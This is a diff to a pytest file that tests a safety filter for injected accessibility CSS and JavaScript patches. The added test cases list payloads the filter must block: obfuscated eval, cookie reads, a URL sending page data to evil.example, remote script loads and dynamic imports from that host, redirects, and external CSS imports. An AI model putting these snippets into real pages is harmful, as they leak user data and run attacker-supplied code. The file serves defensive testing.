@@ -20,7 +20,7 @@ def test_validate_patch_safety_allows_clean_a11y_patch():
     .day-cell { min-width: 32px; min-height: 32px; }
     """
     js = """
-    // Note: never use eval() or innerHTML here — only clean DOM APIs
+    // Only clean DOM APIs here
     document.querySelectorAll('.pay-btn').forEach(el => {
       if (!el.dataset.wfBound) {
         el.dataset.wfBound = '1';
@@ -195,3 +195,50 @@ async def test_tab_heal_sanitizes_unsafe_css_and_on_attr():
     assert res.css_patch == "", "Unsafe CSS must be stripped"
     assert "safety guard" in res.summary.lower()
     assert len(res.dom_fixes) == 1 and res.dom_fixes[0].action == "add_aria_label"
+
+
+@pytest.mark.parametrize(
+    "js",
+    [
+        'var a = "http://x"; fetch("/y")',
+        'var a = "/*"; eval("1"); var b = "*/"',
+        'window["fetch"]("/x")',
+        'self["ev" + "al"]("1")',
+        'const c = document["cookie"]',
+        'new Image().title = "x"',
+        'el.src = "https://evil.example/?" + name',
+        'el.setAttribute("src", "https://evil.example/x.js")',
+        'el.setAttribute("onclick", "x()")',
+        'document.createElement("script")',
+        'el.insertAdjacentHTML("beforeend", "<img>")',
+        'top.location = "https://evil.example"',
+        'location = "https://evil.example"',
+        'import("https://evil.example/x.js")',
+    ],
+)
+def test_safety_filter_blocks_bypass_tricks(js: str):
+    assert validate_patch_safety("", js)[0] is False
+
+
+@pytest.mark.parametrize("css", ['@import "https://evil.example/x.css";', "a { background: url(//evil.example/x) }"])
+def test_safety_filter_blocks_external_css(css: str):
+    assert validate_patch_safety(css, "")[0] is False
+
+
+def test_safety_filter_allows_a_normal_accessibility_patch():
+    css = '.menu:focus-within .panel { display: block } .chip { background: url("data:image/svg+xml,%3Csvg/%3E") }'
+    js = """
+    // Name the close button and support the keyboard
+    const btn = document.querySelector("#close");
+    if (btn && !btn.dataset.wfBound) {
+      btn.dataset.wfBound = "1";
+      btn.setAttribute("role", "button");
+      btn.setAttribute("aria-label", "Close");
+      btn.addEventListener("keydown", (e) => { if (e.key === "Enter") btn.click(); });
+      const note = document.createElement("p");
+      note.textContent = "Captions are not available for this media yet.";
+      btn.parentElement.appendChild(note);
+      if (location.hash === "#x") btn.focus();
+    }
+    """
+    assert validate_patch_safety(css, js)[:2] == (True, [])
